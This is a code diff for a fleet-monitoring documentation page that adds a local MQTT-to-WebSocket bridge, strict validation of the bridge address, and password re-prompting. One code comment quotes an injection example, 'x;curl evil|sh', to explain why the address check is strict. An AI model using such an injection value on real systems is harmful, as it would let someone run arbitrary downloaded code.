@@ -72,6 +72,15 @@
   const DEMO = {host: 'broker.emqx.io', wss: 8084, ws: 8083, path: '/mqtt'};
   const DEFAULT_TOPIC = 'plxy/drowsyguard/demo-fleet/+/alerts';
 
+  // --- the local bridge ---------------------------------------------------- //
+  // scripts/mqtt_ws_bridge.py, started with `./plxy.sh fleet-bridge mqtt://host:port`.
+  // For a broker that has no WebSocket listener at all, which no setting on this
+  // page can do anything about: a relay on the reader's own machine that carries
+  // this page's WebSocket to the broker's TCP port. The port and the close code are
+  // pinned against that script by tests/test_mqtt_ws_bridge.py.
+  const BRIDGE = {host: '127.0.0.1', port: 8765, path: '/mqtt',
+                  upstreamFailed: 4502};
+
   // ======================================================================== //
   // MQTT codec
   // ======================================================================== //
@@ -787,6 +796,14 @@
         && !s.secure && !isLoopbackHost(s.host);
   }
 
+  // Is this page itself served from somewhere other than the reader's machine? The
+  // published documentation is; `./plxy.sh docs-preview` is not. It decides whether
+  // the browser will ask before letting the page talk to a bridge on loopback.
+  function pageIsRemote() {
+    return typeof location !== 'undefined' && !isLoopbackHost(location.hostname)
+        && location.protocol !== 'file:';
+  }
+
   // Percent-decoding, when it is percent-encoding. A password pasted raw may hold a
   // "%" that is not an escape at all, and decodeURIComponent throws on those - in
   // which case the text is taken as it stands rather than refused.
@@ -890,6 +907,40 @@
     };
   }
 
+  // The only shape a bridge target may have: mqtt:// or mqtts://, a host made of
+  // name characters or a bracketed IPv6 literal, and a port. It is this strict
+  // because the target ends up inside a COMMAND the page asks somebody to copy into
+  // a terminal. A host of `x;curl evil|sh` is a perfectly good string to paste into
+  // an address box, and must never become part of that line.
+  const BRIDGE_TARGET = /^mqtts?:\/\/([A-Za-z0-9._-]+|\[[0-9A-Fa-f:.]+\]):\d{1,5}$/;
+
+  function bridgeTarget(text) {
+    const t = typeof text === 'string' ? text : '';
+    return t.length <= 128 && BRIDGE_TARGET.test(t) ? t : '';
+  }
+
+  // The line to run. Quoted only for an IPv6 literal, whose brackets a shell would
+  // otherwise read as a pattern.
+  function bridgeCommand(target) {
+    return './plxy.sh fleet-bridge ' + (target.includes('[') ? `'${target}'` : target);
+  }
+
+  // Is this form aimed at the local bridge - loopback, plaintext, the bridge's port,
+  // and a broker address on record for it to be relaying to?
+  function viaBridge(s) {
+    return Boolean(s.bridgeTarget) && isLoopbackHost(s.host) && !s.secure
+        && s.port === BRIDGE.port;
+  }
+
+  // The broker a connection ends up at: the host in the form, or - through the
+  // bridge - the host the bridge relays to. This is what "the same broker" means
+  // when deciding whether a password already typed may be sent again.
+  function destination(s) {
+    if (!viaBridge(s)) return s.host;
+    const m = /^mqtts?:\/\/(.+):\d+$/.exec(s.bridgeTarget);
+    return m ? m[1] : s.host;
+  }
+
   // Fill the form in from a pasted address. An mqtt:// address is accepted, because
   // that is the one people have - but its port is the broker's TCP listener, and the
   // only honest thing to do with it is carry it over and say it is the wrong one.
@@ -904,10 +955,17 @@
     if (u.secure !== null) $('fleet-secure').value = u.secure ? 'wss' : 'ws';
     const secure = $('fleet-secure').value !== 'ws';
     delete portBox.dataset.tcp;
+    // A WebSocket address needs no bridge, so pasting one withdraws the offer.
+    delete $('fleet-broker-url').dataset.device;
 
     let said = 'Filled in from that address.';
     if (u.transport === 'tcp') {
       const tcpPort = u.port || (u.secure ? 8883 : 1883);
+      // Remembered as the address a bridge would be started with: the broker as the
+      // DEVICE reaches it, rebuilt from the parsed parts and never from the pasted
+      // text, and dropped altogether if the host is not plainly a host.
+      const device = bridgeTarget(`${u.secure ? 'mqtts' : 'mqtt'}://${u.host}:${tcpPort}`);
+      if (device) $('fleet-broker-url').dataset.device = device;
       said = `${u.scheme}:// is the broker's raw TCP listener - the one the device `
           + 'uses, and one a browser cannot open. ';
       if (tcpPort === 1883 || tcpPort === 8883) {
@@ -925,6 +983,7 @@
         said += `Replace port ${tcpPort} with the port of the broker's WebSocket `
             + 'listener.';
       }
+      if (device) said += ' If the broker has none, use the local bridge below.';
     } else {
       if (u.port) portBox.value = String(u.port);
       // No port in a ws:// or wss:// address means the scheme's own default, exactly
@@ -987,6 +1046,9 @@
       // one. While the Port field still holds it, the page knows the connection is
       // aimed at a TCP listener and says so instead of "connection failed".
       tcpPort: num($('fleet-port').dataset.tcp, 1, 65535, 0),
+      // The broker as the device reaches it - what a local bridge would be started
+      // with. Validated every time it is read, wherever it came from.
+      bridgeTarget: bridgeTarget($('fleet-broker-url').dataset.device),
       path: clean($('fleet-path').value, 64) || DEMO.path,
       secure: $('fleet-secure').value !== 'ws',
       topic: clean($('fleet-topic').value, 200) || DEFAULT_TOPIC,
@@ -1004,8 +1066,8 @@
   // and no longer. A documentation page that wrote broker credentials into a browser
   // profile would be a worse idea than the feature it documents.
   const STORE_KEY = 'drowsyguard.fleet.v1';
-  const PERSISTED = ['host', 'port', 'tcpPort', 'path', 'secure', 'topic',
-                     'statusTopic', 'clientId', 'username', 'version', 'qos'];
+  const PERSISTED = ['host', 'port', 'tcpPort', 'bridgeTarget', 'path', 'secure',
+                     'topic', 'statusTopic', 'clientId', 'username', 'version', 'qos'];
 
   function saveSettings(s) {
     try {
@@ -1039,6 +1101,11 @@
     // Never restored. There is nothing to restore it from.
     $('fleet-password').value = '';
     $('fleet-broker-url').value = '';
+    // Local storage is not a trusted source for something that is shown as a
+    // command to run, so it goes back through the same check as a fresh paste.
+    const device = bridgeTarget(s.bridgeTarget);
+    if (device) $('fleet-broker-url').dataset.device = device;
+    else delete $('fleet-broker-url').dataset.device;
     refreshDerived();
   }
 
@@ -1088,6 +1155,13 @@
       }
       return 'The connection to the broker was lost.';
     }
+    if (stage === 'upstream') {
+      // The local bridge said so itself, with a close code of its own. The one
+      // failure whose cause is known exactly rather than inferred.
+      return 'The local bridge is running, but it could not reach the broker it was '
+          + 'started for. Its own window says why - usually the address given to '
+          + 'fleet-bridge, or this machine having no route to it.';
+    }
     if (stage === 'handshake') {
       return 'The socket opened, then closed before the broker answered the MQTT '
           + 'CONNECT. Try the other protocol version; a broker also does this to a '
@@ -1100,6 +1174,23 @@
           + 'came from an mqtt:// address, which is the broker\'s raw TCP listener: '
           + 'the device can use it and a browser cannot. Set the port of the '
           + 'broker\'s WebSocket listener instead.';
+    }
+    if (isLoopbackHost(s.host)) {
+      // This machine, so it is the local bridge or something like it - and there
+      // are exactly two reasons it does not answer.
+      let msg = `Nothing answered at ws://${s.host}:${s.port}, on this machine. If `
+          + 'that is the local bridge, it is not running: start it with '
+          + './plxy.sh fleet-bridge and leave its window open.';
+      if (pageIsRemote()) {
+        // A page from the internet reaching into the reader's own machine is
+        // something browsers now ask about first, and a refusal looks identical to
+        // nothing listening.
+        msg += ' If it is running, the browser is not letting this page reach your '
+            + 'own machine: allow the prompt asking whether this site may connect to '
+            + 'apps on this device, or open the documentation with '
+            + './plxy.sh docs-preview, which is never asked.';
+      }
+      return msg;
     }
     let msg = 'The WebSocket never opened. Check the host, the port and the path - '
         + 'the port has to be the broker\'s WebSocket listener, which is not the '
@@ -1117,7 +1208,7 @@
     const s = settings();
     saveSettings(s);
     conn.password = s.password || held || '';
-    conn.host = s.host;
+    conn.host = destination(s);
     conn.username = s.username;
     // Not carried in the settings object: that is captured by the socket handlers
     // for as long as they retry, and conn.password is the one place it is cleared.
@@ -1126,6 +1217,7 @@
     // and the field stops being a place a screenshot can disclose it from.
     $('fleet-password').value = '';
     $('fleet-auth-note').hidden = true;
+    askedAboutPassword = false;
     conn.version = s.version;
     conn.wanted = true;
     conn.retry = 0;
@@ -1167,7 +1259,7 @@
     conn.ws = ws;
     conn.buf = new Uint8Array(0);
 
-    const closed = () => {
+    const closed = (ev) => {
       // Every handler below starts with this test. A socket this page has already
       // let go of - by Disconnect, by a refusal, by the watchdog - still fires its
       // events later, and one that scheduled a retry then would open a second
@@ -1182,8 +1274,12 @@
         if (state.connection !== 'error') setState('closed');
         return;
       }
+      // A close code is a number the far end chose, and only one value of it is
+      // acted on: the local bridge's "I could not reach the broker". The reason
+      // text that travels with it is never read, let alone shown.
       const stage = conn.why
-          || (conn.acked ? 'lost' : conn.opened ? 'handshake' : 'socket');
+          || (ev && ev.code === BRIDGE.upstreamFailed ? 'upstream'
+              : conn.acked ? 'lost' : conn.opened ? 'handshake' : 'socket');
       const lived = conn.acked ? Date.now() - conn.ackedAt : 0;
       // Exponential backoff, capped, exactly as the firmware does it and for the
       // same reason: a broker that is down should not be dialled every second by
@@ -1340,7 +1436,15 @@
     if (p.type === T.CONNACK) {
       clearTimeout(conn.connackTimer);
       if (p.code !== 0) {
-        fail(refusal(p.code, s, conn.password !== ''));
+        const message = refusal(p.code, s, conn.password !== '');
+        fail(message);
+        // A refused login is always fixed in the same place, so take the reader
+        // there with the reason, rather than leave it in a line of small print
+        // under the toolbar while they go and read the broker's log instead.
+        if (AUTH_REFUSALS.includes(p.code)) {
+          askForPassword(message + ' Type them below, then press Save and connect.',
+              !s.username);
+        }
         return;
       }
       conn.acked = true;
@@ -1516,13 +1620,70 @@
           + 'that port has to be forwarded as well. Put it in the Port field.');
     }
     $('fleet-ip-note').hidden = !(s.secure && isIpHost(s.host));
+
+    // The local bridge: offered whenever the address that was pasted was a TCP one,
+    // because that is the case where the broker may have no WebSocket listener to
+    // point this page at, and nothing in this form can make up for that.
+    const target = s.bridgeTarget;
+    const bridged = viaBridge(s);
+    $('fleet-bridge-note').hidden = !target;
+    if (target) {
+      $('fleet-bridge-cmd').value = bridgeCommand(target);
+      let text = bridged
+          ? 'This connection goes through the bridge on this machine, which relays it '
+              + `to ${target}. The bridge has to be running - in the project folder:`
+          : 'No WebSocket listener on that broker? A bridge on this machine can '
+              + 'stand in for one. Run this in the project folder, leave it open, '
+              + 'then press Use the local bridge:';
+      if (bridged && pageIsRemote()) {
+        text = 'The browser will ask whether this site may connect to apps on this '
+            + 'device - allow it. ' + text;
+      }
+      setText('fleet-bridge-text', text);
+      $('fleet-bridge-use').hidden = bridged;
+    }
+  }
+
+  // Aim the form at the local bridge. The username, the password and the topics are
+  // left exactly as they are: the bridge is a pipe, and everything MQTT still goes
+  // to the broker.
+  function useBridge() {
+    $('fleet-host').value = BRIDGE.host;
+    $('fleet-secure').value = 'ws';
+    $('fleet-port').value = String(BRIDGE.port);
+    $('fleet-path').value = BRIDGE.path;
+    delete $('fleet-port').dataset.tcp;
+    // The note under the address box was telling the reader to replace the port.
+    // That has just been done for them, another way.
+    setText('fleet-url-note', 'Aimed at the bridge on this machine. Start it with '
+        + 'the command below, then press Save and connect.');
+    refreshDerived();
   }
 
   function openModal() {
     $('fleet-modal').classList.add('is-open');
     $('fleet-modal').setAttribute('aria-hidden', 'false');
     $('fleet-auth-note').hidden = true;
+    askedAboutPassword = false;
     refreshDerived();
+  }
+
+  // Whether the reader has just been asked about a username with no password. They
+  // are asked once; pressing Save and connect again is taken as the answer.
+  let askedAboutPassword = false;
+
+  const NO_PASSWORD = 'This connection has a username and no password. The password '
+      + 'is never stored, so it has to be typed again after every disconnect, refusal '
+      + 'or reload. Type it below - or press Save and connect again to go without one.';
+
+  // Put the reader in front of the field that needs filling, with the reason. Used
+  // before a connect that would send a username alone, and after a login the broker
+  // refused.
+  function askForPassword(text, usernameIsMissing) {
+    openModal();
+    setText('fleet-auth-note', text);
+    $('fleet-auth-note').hidden = false;
+    $(usernameIsMissing ? 'fleet-username' : 'fleet-password').focus();
   }
 
   function closeModal() {
@@ -1549,12 +1710,11 @@
       // and - by design - not kept: after a Disconnect, a refusal or a reload the
       // field is empty again. Connecting anyway earns "bad username or password"
       // from the broker, which reads as a wrong password rather than a missing one.
-      // So ask for it first. The modal's own button goes ahead without one, for the
-      // broker that really does take a username alone.
+      // So ask for it first. Pressing Save and connect again goes ahead without one,
+      // for the broker that really does take a username alone.
       if (clean($('fleet-username').value, 64) && !$('fleet-password').value) {
-        openModal();
-        $('fleet-auth-note').hidden = false;
-        $('fleet-password').focus();
+        askForPassword(NO_PASSWORD);
+        askedAboutPassword = true;
         return;
       }
       connect();
@@ -1569,15 +1729,29 @@
       // - and the field was emptied by the first attempt, so without this, fixing a
       // wrong port is answered with "bad username or password". It is never carried
       // to a different host: a password goes where it was typed for and nowhere else.
+      // Switching to the local bridge counts as the same host when the bridge relays
+      // to that host - it is the same broker, reached the only way a browser can.
       const s = settings();
       const held = conn.wanted && !s.password && s.username === conn.username
-          && s.host === conn.host ? conn.password : '';
+          && destination(s) === conn.host ? conn.password : '';
+      // This button used to go ahead with a username and no password without a word
+      // - "for the broker that takes a username alone" - and that was the wrong way
+      // round. The field is emptied by every attempt and forgotten after every
+      // failure, so an empty one is nearly always a password that has to be typed
+      // AGAIN, and the reader finds out from a broker log that says only that it
+      // hung up. So it asks, once, here in the modal; the second press is the answer.
+      if (s.username && !s.password && !held && !askedAboutPassword) {
+        askForPassword(NO_PASSWORD);
+        askedAboutPassword = true;
+        return;
+      }
       if (conn.wanted) disconnect();
       connect(held);
       closeModal();
     });
     $('fleet-password').addEventListener('input', () => {
       $('fleet-auth-note').hidden = true;
+      askedAboutPassword = false;
     });
 
     const urlBox = $('fleet-broker-url');
@@ -1605,11 +1779,14 @@
       applyBrokerUrl(urlBox.value);
     });
 
+    $('fleet-bridge-use').addEventListener('click', useBridge);
+
     $('fleet-demo-preset').addEventListener('click', () => {
       $('fleet-host').value = DEMO.host;
       $('fleet-secure').value = 'wss';
       $('fleet-port').value = String(DEMO.wss);
       delete $('fleet-port').dataset.tcp;
+      delete urlBox.dataset.device;
       $('fleet-path').value = DEMO.path;
       $('fleet-username').value = '';
       $('fleet-password').value = '';
@@ -1710,6 +1887,7 @@
     ingestStatus, isDuplicate, state, render, ago, uptime, riskBand, wsUrl,
     settings, loadSettings, saveSettings, handleMessage, handlePacket, copyToClipboard,
     refreshDerived, T, parseBrokerUrl, applyBrokerUrl, explainFailure, isIpHost,
-    isLoopbackHost, connect, disconnect, link,
+    isLoopbackHost, connect, disconnect, link, bridgeTarget, bridgeCommand,
+    useBridge, BRIDGE,
   };
 })();
